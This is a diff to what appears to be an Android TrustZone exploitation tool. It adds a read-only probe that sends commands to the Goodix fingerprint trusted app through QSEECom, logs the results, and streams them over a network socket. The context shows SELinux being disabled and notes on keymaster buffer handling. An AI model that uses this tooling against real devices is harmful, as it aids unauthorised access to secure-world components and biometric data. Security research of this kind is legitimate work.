@@ -64,6 +64,7 @@ static int g_fpc_enrol;
 static int g_fpc_var;
 static int g_fpc_mt;
 static int g_fpc_end;
+static int g_gx;
 static int g_net_fd = -1;
 static const char *g_seq;
 static const char *g_go_path = "/data/local/tmp/root_go";
@@ -3252,6 +3253,46 @@ out:
     close(ion);
 }
 
+/* goodixfp safe probe: plain QSEECom send_cmd, req {cmd,p0,p1,p2},
+ * response at rsp, in-band status byte at rsp+0x800. Read-only cmds:
+ * 42 build, 18 status, 44 enroll count, 68 max enroll, 35 hw info,
+ * 60 image-base status; 0x6f invalid oracle. Gated by --gx. */
+static void gx_probe(FILE *o)
+{
+    char ln[256];
+    struct QSEECom_handle *h = NULL;
+    int sr = QSEECom_start_app(&h, "/firmware/image", "goodixfp", 0x2000);
+    snprintf(ln, sizeof(ln), "== gx start rc=%d h=%p errno=%d\n", sr, (void *)h, errno);
+    fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    if (sr != 0 || !h) return;
+    uint8_t *base = *(uint8_t **)h;
+    uint32_t blen = *(uint32_t *)((char *)h + 8);
+    snprintf(ln, sizeof(ln), "== gx buf=%p len=%u\n", (void *)base, blen);
+    fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    if (!base || blen < 0x1000) { QSEECom_shutdown_app(&h); return; }
+    {
+        uint8_t *rsp = base + 0x100;
+        static const uint32_t cmds[] = { 42, 18, 44, 68, 35, 60, 0x6f };
+        for (size_t i = 0; i < sizeof(cmds) / sizeof(cmds[0]); i++) {
+            memset(base, 0, 0x40);
+            ((uint32_t *)base)[0] = cmds[i];
+            memset(rsp, 0, 0x900);
+            rsp[0x800] = 0xff;
+            errno = 0; send_alarmed = 0; alarm(8);
+            int rc = QSEECom_send_cmd(h, base, 0x10, rsp, 0x900);
+            alarm(0);
+            uint32_t *rw = (uint32_t *)rsp;
+            snprintf(ln, sizeof(ln),
+                     "== gx cmd=%u rc=%d%s st=%08x inb=%02x w1=%08x w2=%08x\n",
+                     cmds[i], rc, send_alarmed ? " ALARM" : "",
+                     rw[0], rsp[0x800], rw[1], rw[2]);
+            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+            if (send_alarmed) break;
+        }
+    }
+    QSEECom_shutdown_app(&h);
+}
+
 /* Legacy keymaster v0 (cmd 1..4 -> handler 0x1745c). The handler takes
  * (u32@+4, u32@+8) as the physical address and length of a registered
  * buffer. The userspace lib attaches to the already-loaded keymaster app
@@ -3832,6 +3873,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--fpc-enrol-var")) g_fpc_var = 1;
         else if (!strcmp(argv[i], "--fpc-multitouch")) g_fpc_mt = 1;
         else if (!strcmp(argv[i], "--fpc-end")) g_fpc_end = 1;
+        else if (!strcmp(argv[i], "--gx")) g_gx = 1;
         else if (!strcmp(argv[i], "--tries") && i + 1 < argc) g_tries = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--hog-mb") && i + 1 < argc) hog_mb = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--seq") && i + 1 < argc) g_seq = argv[++i];
@@ -3922,6 +3964,20 @@ int main(int argc, char **argv) {
     maybe_start_kmsg();
     if (g_km_inline || g_km_ion) ion_snapshot();
     setenforce0();
+
+    /* goodixfp safe probe session. */
+    if (g_gx) {
+        char fp[64];
+        snprintf(fp, sizeof(fp), "/data/local/tmp/fpc_enr_%d.txt", getpid());
+        FILE *fo = fopen(fp, "w");
+        if (!fo) return 1;
+        setvbuf(fo, NULL, _IONBF, 0);
+        fprintf(fo, "== gx uid=%d pid=%d\n", getuid(), getpid());
+        gx_probe(fo);
+        fclose(fo);
+        sync();
+        return 0;
+    }
 
     /* Full enrolment + end_enrol (commits the wrapped template DB). */
     if (g_fpc_end) {
